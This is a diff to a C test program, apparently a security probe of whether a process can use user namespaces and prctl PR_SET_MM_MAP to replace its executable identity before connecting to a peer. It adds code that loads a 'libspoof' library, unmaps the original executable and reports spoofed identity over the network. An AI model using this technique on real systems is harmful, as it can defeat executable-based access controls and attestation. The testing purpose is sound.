@@ -4,6 +4,7 @@
  */
 #define _GNU_SOURCE
 #include <arpa/inet.h>
+#include <dlfcn.h>
 #include <errno.h>
 #include <fcntl.h>
 #include <linux/prctl.h>
@@ -262,37 +263,57 @@ int main(int argc, char **argv)
     memset(&zero, 0, sizeof(zero));
     try_mm_map("unprivileged_zero_map_exe_fd_set", &zero, (unsigned int)xfd, 1);
 
+    typedef void (*spoof_fn_t)(int, unsigned long, unsigned long,
+                               const void *, unsigned int,
+                               const void *, unsigned int,
+                               const char *, unsigned int);
+    void *sh = dlopen("/opt/obsidian-identity/lib/libspoof.so",
+                      RTLD_NOW | RTLD_LOCAL);
+    spoof_fn_t spoof_fn = sh ? (spoof_fn_t)dlsym(sh, "spoof_after_unmap") : NULL;
+    if (!spoof_fn) {
+        const char *de = dlerror();
+        printf("LIBSPOOF_UNAVAILABLE dlerror=%s\n", de ? de : "unknown");
+    }
+
+    uid_t orig_uid = getuid();
+    gid_t orig_gid = getgid();
     errno = 0;
     int urc = unshare(CLONE_NEWUSER);
     int uerr = errno;
     printf("TEST=unshare(CLONE_NEWUSER) rc=%d errno=%d (%s)\n",
            urc, uerr, uerr ? strerror(uerr) : "none");
     fflush(stdout);
+    int userns_ready = 0;
     if (urc == 0) {
-        uid_t uid = getuid();
-        gid_t gid = getgid();
         FILE *f = fopen("/proc/self/setgroups", "w");
         if (f) {
             fputs("deny\n", f);
             fclose(f);
         }
-        char map[64];
-        snprintf(map, sizeof(map), "0 %d 1\n", (int)uid);
+        char mapbuf[64];
+        snprintf(mapbuf, sizeof(mapbuf), "0 %d 1\n", (int)orig_uid);
         f = fopen("/proc/self/uid_map", "w");
         if (f) {
-            fputs(map, f);
+            if (fputs(mapbuf, f) < 0)
+                printf("UID_MAP_WRITE_FAIL errno=%d (%s)\n", errno, strerror(errno));
             fclose(f);
+        } else {
+            printf("UID_MAP_OPEN_FAIL errno=%d (%s)\n", errno, strerror(errno));
         }
-        snprintf(map, sizeof(map), "0 %d 1\n", (int)gid);
+        snprintf(mapbuf, sizeof(mapbuf), "0 %d 1\n", (int)orig_gid);
         f = fopen("/proc/self/gid_map", "w");
         if (f) {
-            fputs(map, f);
+            if (fputs(mapbuf, f) < 0)
+                printf("GID_MAP_WRITE_FAIL errno=%d (%s)\n", errno, strerror(errno));
             fclose(f);
+        } else {
+            printf("GID_MAP_OPEN_FAIL errno=%d (%s)\n", errno, strerror(errno));
         }
         if (setresgid(0, 0, 0) != 0)
             printf("SETRESGID_FAIL errno=%d (%s)\n", errno, strerror(errno));
         if (setresuid(0, 0, 0) != 0)
             printf("SETRESUID_FAIL errno=%d (%s)\n", errno, strerror(errno));
+        userns_ready = (geteuid() == 0);
         report_status("USERNS_ROOT");
         report_exe("USERNS_ROOT_BEFORE");
         try_exe_file("userns_exe_file_fd", xfd);
@@ -303,6 +324,57 @@ int main(int argc, char **argv)
                    (unsigned int)xfd, 1);
         try_mm_map("userns_mm_map_exe_fd_unset", &valid_userns,
                    (unsigned int)-1, 0);
+
+        /* Test whether unmapping the old executable allows mm->exe_file
+         * replacement while code runs from a separate shared object. */
+        if (userns_ready && spoof_fn && ip && port > 0) {
+            char exe_path[512] = "";
+            ssize_t er = readlink("/proc/self/exe", exe_path, sizeof(exe_path) - 1);
+            if (er > 0)
+                exe_path[er] = '\0';
+            unsigned long min_start = ~0UL, max_end = 0;
+            FILE *mf = fopen("/proc/self/maps", "r");
+            char line[1024];
+            while (mf && fgets(line, sizeof(line), mf)) {
+                if (exe_path[0] && strstr(line, exe_path)) {
+                    unsigned long s = 0, e = 0;
+                    if (sscanf(line, "%lx-%lx", &s, &e) == 2) {
+                        if (s < min_start)
+                            min_start = s;
+                        if (e > max_end)
+                            max_end = e;
+                    }
+                }
+            }
+            if (mf)
+                fclose(mf);
+            struct my_prctl_mm_map unmap_map;
+            fill_valid_map(&unmap_map);
+            unmap_map.exe_fd = (unsigned int)xfd;
+            struct sockaddr_in dst;
+            memset(&dst, 0, sizeof(dst));
+            dst.sin_family = AF_INET;
+            if (inet_pton(AF_INET, ip, &dst.sin_addr) != 1 ||
+                max_end <= min_start) {
+                printf("SPOOF_UNMAP_NOT_TESTED ip_parse_or_maps_failed\n");
+            } else {
+                dst.sin_port = htons((uint16_t)port);
+                char payload[256];
+                int plen = snprintf(payload, sizeof(payload),
+                                    "OBSIDIAN-IDENTITY/1 case=spoof_userns_unmap "
+                                    "client=Yspoof pid=%ld exe=%s\n",
+                                    (long)getpid(), exe_path);
+                printf("SPOOF_UNMAP_CALL start=0x%lx end=0x%lx\n",
+                       min_start, max_end);
+                fflush(stdout);
+                spoof_fn(xfd, min_start, max_end, &unmap_map,
+                         (unsigned int)sizeof(unmap_map), &dst,
+                         (unsigned int)sizeof(dst), payload,
+                         (unsigned int)plen);
+                printf("SPOOF_UNMAP_RETURNED\n");
+                fflush(stdout);
+            }
+        }
     }
     if (ip && port > 0)
         connect_once(ip, port, "spoof_final");
